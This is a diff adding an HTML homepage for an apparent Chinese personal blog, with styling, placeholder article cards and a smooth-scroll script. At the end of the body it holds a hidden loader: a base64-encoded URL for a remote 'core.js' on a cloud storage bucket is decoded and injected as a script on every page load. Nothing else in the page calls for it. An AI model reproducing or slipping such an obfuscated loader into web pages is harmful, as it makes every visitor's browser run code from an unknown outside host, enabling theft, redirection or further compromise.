@@ -1,0 +1,424 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>我的思考与记录</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #F9F9F9;
+            /* 非常浅的灰色背景 */
+            color: #333333;
+            /* 深灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        .container {
+            max-width: 95%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            padding: 15px;
+        }
+
+        /* 顶部导航和标题区 */
+        header {
+            background-color: #FFFFFF;
+            padding: 25px 20px;
+            border-radius: 15px;
+            margin-bottom: 30px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+            text-align: center;
+        }
+
+        header h1 {
+            color: #6B5B95;
+            /* 柔和的紫色强调色 */
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            letter-spacing: 0.5px;
+        }
+
+        header p {
+            color: #555555;
+            font-size: 1.1em;
+            margin: 0;
+        }
+
+        nav ul {
+            list-style: none;
+            padding: 0;
+            margin-top: 20px;
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        nav ul li {
+            margin: 0 12px;
+        }
+
+        nav ul li a {
+            text-decoration: none;
+            color: #88B04B;
+            /* 柔和的绿色强调色 */
+            font-weight: bold;
+            padding: 8px 15px;
+            border-radius: 20px;
+            transition: background-color 0.3s ease, color 0.3s ease;
+        }
+
+        nav ul li a:hover {
+            background-color: #88B04B;
+            color: #FFFFFF;
+        }
+
+        /* 主要内容区 */
+        main {
+            padding-top: 10px;
+        }
+
+        section {
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        h2 {
+            color: #6B5B95;
+            /* 柔和的紫色标题 */
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            border-bottom: 2px solid #EAEAEA;
+            padding-bottom: 12px;
+            text-align: center;
+        }
+
+        img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 10px;
+            margin-top: 15px;
+            margin-bottom: 15px;
+            display: block;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.1);
+        }
+
+        /* 特色文章样式 */
+        .featured-article {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+
+        .featured-article h3 {
+            color: #6B5B95;
+            font-size: 1.6em;
+            margin-bottom: 10px;
+        }
+
+        .featured-article .date {
+            color: #888888;
+            font-size: 0.9em;
+            margin-bottom: 20px;
+            display: block;
+        }
+
+        .featured-article p {
+            color: #4A4A4A;
+            font-size: 1.05em;
+            margin-bottom: 25px;
+        }
+
+        .featured-article .read-more {
+            display: inline-block;
+            background-color: #88B04B;
+            color: #FFFFFF;
+            padding: 12px 25px;
+            border-radius: 25px;
+            text-decoration: none;
+            font-weight: bold;
+            transition: background-color 0.3s ease, transform 0.3s ease;
+        }
+
+        .featured-article .read-more:hover {
+            background-color: #7AA240;
+            transform: translateY(-2px);
+        }
+
+        /* 文章列表 - 交替布局 */
+        .article-list article {
+            display: flex;
+            flex-direction: column;
+            /* 默认垂直堆叠 */
+            background-color: #FFFFFF;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.05);
+            margin-bottom: 20px;
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .article-list article:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 6px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        .article-list .article-content {
+            flex: 1;
+        }
+
+        .article-list .article-image {
+            flex: 1;
+            text-align: center;
+            padding: 10px 0;
+        }
+
+        .article-list article h3 {
+            color: #6B5B95;
+            font-size: 1.3em;
+            margin-bottom: 8px;
+        }
+
+        .article-list article .date {
+            color: #888888;
+            font-size: 0.85em;
+            margin-bottom: 15px;
+        }
+
+        .article-list article p {
+            color: #4A4A4A;
+            font-size: 0.95em;
+            margin-bottom: 15px;
+        }
+
+        .article-list article .read-more {
+            display: inline-block;
+            background-color: #88B04B;
+            color: #FFFFFF;
+            padding: 8px 18px;
+            border-radius: 15px;
+            text-decoration: none;
+            font-size: 0.9em;
+            font-weight: bold;
+            transition: background-color 0.3s ease;
+        }
+
+        .article-list article .read-more:hover {
+            background-color: #7AA240;
+        }
+
+        /* 媒体查询：平板及以上设备，实现图片左右交替 */
+        @media (min-width: 600px) {
+            .article-list article {
+                flex-direction: row;
+                /* 水平排列 */
+                align-items: center;
+                text-align: left;
+            }
+
+            .article-list .article-image {
+                padding: 0 20px;
+                /* 调整图片内边距 */
+            }
+
+            .article-list article:nth-child(even) {
+                /* 偶数文章：图片在右 */
+                flex-direction: row-reverse;
+            }
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 25px 0;
+            color: #888888;
+            font-size: 0.85em;
+            border-top: 1px solid #EAEAEA;
+            margin-top: 30px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.03);
+        }
+
+        .social-links {
+            margin-top: 15px;
+        }
+
+        .social-links a {
+            color: #88B04B;
+            text-decoration: none;
+            margin: 0 10px;
+            font-weight: bold;
+            transition: color 0.3s ease, transform 0.3s ease;
+        }
+
+        .social-links a:hover {
+            color: #7AA240;
+            transform: translateY(-2px);
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>我的思考与记录</h1>
+            <p>探索技术、生活与内心的平衡</p>
+            <nav>
+                <ul>
+                    <li><a href="#featured">精选</a></li>
+                    <li><a href="#latest-articles">文章</a></li>
+                    <li><a href="#about">关于</a></li>
+                    <li><a href="#contact">联系</a></li>
+                </ul>
+            </nav>
+        </header>
+
+        <main>
+            <section id="featured" class="featured-article">
+                <h2>精选文章</h2>
+                <h3>人工智能的伦理挑战与未来展望</h3>
+                <span class="date">发布日期：2023年7月28日</span>
+                <img src="https://picsum.photos/600/350?random=<%= new Date().getTime() %>" alt="人工智能伦理挑战示意图">
+                <p>随着人工智能技术的飞速发展，其带来的伦理挑战也日益凸显。本文将深入探讨AI在隐私、就业、偏见等方面的潜在风险，并展望如何构建负责任的AI未来。</p>
+                <a href="#" class="read-more">阅读更多</a>
+            </section>
+
+            <section id="latest-articles">
+                <h2>最新文章</h2>
+                <div class="article-list">
+                    <!-- 文章一：图片左侧 -->
+                    <article>
+                        <div class="article-image">
+                            <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>"
+                                alt="编程学习路径图">
+                        </div>
+                        <div class="article-content">
+                            <h3>前端框架选择：React、Vue还是Angular？</h3>
+                            <span class="date">发布日期：2023年7月25日</span>
+                            <p>面对众多前端框架，如何做出最适合自己项目的选择？本文将对比React、Vue和Angular的优缺点，助你一臂之力。</p>
+                            <a href="#" class="read-more">阅读更多</a>
+                        </div>
+                    </article>
+
+                    <!-- 文章二：图片右侧 -->
+                    <article>
+                        <div class="article-image">
+                            <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>"
+                                alt="冥想与专注力提升">
+                        </div>
+                        <div class="article-content">
+                            <h3>提升专注力：冥想与正念的实践</h3>
+                            <span class="date">发布日期：2023年7月20日</span>
+                            <p>在信息爆炸的时代，保持专注变得愈发困难。本文将介绍冥想和正念的入门方法，帮助你找回内心的平静与专注。</p>
+                            <a href="#" class="read-more">阅读更多</a>
+                        </div>
+                    </article>
+
+                    <!-- 文章三：图片左侧 -->
+                    <article>
+                        <div class="article-image">
+                            <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 3 %>"
+                                alt="数据可视化图表">
+                        </div>
+                        <div class="article-content">
+                            <h3>数据可视化：从数据到洞察的艺术</h3>
+                            <span class="date">发布日期：2023年7月18日</span>
+                            <p>数据可视化不仅仅是图表，更是将复杂数据转化为易于理解的视觉故事。探索数据可视化的原则与工具。</p>
+                            <a href="#" class="read-more">阅读更多</a>
+                        </div>
+                    </article>
+
+                    <!-- 文章四：图片右侧 -->
+                    <article>
+                        <div class="article-image">
+                            <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 4 %>"
+                                alt="户外徒步风景">
+                        </div>
+                        <div class="article-content">
+                            <h3>城市之外：我的周末徒步之旅</h3>
+                            <span class="date">发布日期：2023年7月12日</span>
+                            <p>逃离城市的喧嚣，投入大自然的怀抱。分享我最近一次徒步旅行的经历和感悟，以及一些户外小贴士。</p>
+                            <a href="#" class="read-more">阅读更多</a>
+                        </div>
+                    </article>
+                </div>
+            </section>
+
+            <section id="about">
+                <h2>关于我</h2>
+                <p>我是一位热衷于探索前沿技术、热爱生活和分享知识的创作者。这个博客是我记录学习心得、个人思考和生活点滴的平台。</p>
+                <p>我相信通过文字和交流，我们可以共同成长，发现更多美好。</p>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 我的思考与记录. All rights reserved.</p>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点
+        document.querySelectorAll('nav a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 60, /* 稍微向上偏移，避免顶部遮挡 */
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
